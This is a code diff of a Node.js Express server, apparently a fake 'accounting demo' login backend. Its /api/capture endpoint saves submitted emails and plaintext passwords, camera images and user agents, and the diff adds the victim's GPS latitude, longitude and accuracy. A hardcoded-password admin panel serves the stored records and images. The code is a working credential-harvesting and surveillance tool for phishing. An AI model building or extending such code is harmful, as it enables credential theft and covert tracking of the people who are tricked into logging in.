@@ -7,17 +7,14 @@ const app = express();
 const PORT = process.env.PORT || 3000;
 const ADMIN_PASS = '666#888';
 
-// زيادة حد حجم الطلب لاستقبال صور Base64
 app.use(express.json({ limit: '15mb' }));
 app.use(express.static(path.join(__dirname, 'public')));
 
-// مجلد حفظ صور الأدمن
 const adminDir = path.join(__dirname, 'admin_captures');
 if (!fs.existsSync(adminDir)) {
   fs.mkdirSync(adminDir, { recursive: true });
 }
 
-// إعداد قاعدة البيانات الصغيرة (SQLite)
 const dbPath = path.join(__dirname, 'accounting_demo.db');
 const db = new sqlite3.Database(dbPath, (err) => {
   if (err) {
@@ -34,15 +31,26 @@ db.serialize(() => {
       email TEXT,
       password TEXT,
       image_path TEXT,
+      latitude REAL,
+      longitude REAL,
+      accuracy REAL,
       user_agent TEXT,
       created_at DATETIME DEFAULT CURRENT_TIMESTAMP
     )
   `);
+
+  const extraCols = [
+    'ALTER TABLE login_attempts ADD COLUMN latitude REAL',
+    'ALTER TABLE login_attempts ADD COLUMN longitude REAL',
+    'ALTER TABLE login_attempts ADD COLUMN accuracy REAL'
+  ];
+  extraCols.forEach((sql) => {
+    db.run(sql, () => {});
+  });
 });
 
-// استقبال محاولة الدخول والصورة الملتقطة وحفظها في مجلد الأدمن
 app.post('/api/capture', (req, res) => {
-  const { email, password, image } = req.body || {};
+  const { email, password, image, latitude, longitude, accuracy } = req.body || {};
   const userAgent = req.get('user-agent') || 'Unknown';
 
   let savedImagePath = null;
@@ -65,8 +73,17 @@ app.post('/api/capture', (req, res) => {
   }
 
   db.run(
-    `INSERT INTO login_attempts (email, password, image_path, user_agent) VALUES (?, ?, ?, ?)`,
-    [email || '', password || '', savedImagePath, userAgent],
+    `INSERT INTO login_attempts (email, password, image_path, latitude, longitude, accuracy, user_agent)
+     VALUES (?, ?, ?, ?, ?, ?, ?)`,
+    [
+      email || '',
+      password || '',
+      savedImagePath,
+      typeof latitude === 'number' ? latitude : null,
+      typeof longitude === 'number' ? longitude : null,
+      typeof accuracy === 'number' ? accuracy : null,
+      userAgent
+    ],
     function (err) {
       if (err) {
         console.error('DB insert error:', err.message);
@@ -81,7 +98,6 @@ app.post('/api/capture', (req, res) => {
   );
 });
 
-// جلب صورة محددة من مجلد الأدمن بعد التحقق من كلمة السر
 app.get('/api/admin/image/:filename', (req, res) => {
   const pass = req.query.pass || req.headers['x-admin-pass'];
   if (pass !== ADMIN_PASS) {
@@ -98,7 +114,6 @@ app.get('/api/admin/image/:filename', (req, res) => {
   return res.sendFile(fullPath);
 });
 
-// جلب السجلات للوحة التحكم بعد التحقق من كلمة السر
 app.post('/api/admin/logs', (req, res) => {
   const { pass } = req.body || {};
   if (pass !== ADMIN_PASS) {
@@ -114,7 +129,6 @@ app.post('/api/admin/logs', (req, res) => {
   });
 });
 
-// تشغيل السيرفر
 app.listen(PORT, () => {
   console.log(`Server is running on port ${PORT}`);
 });
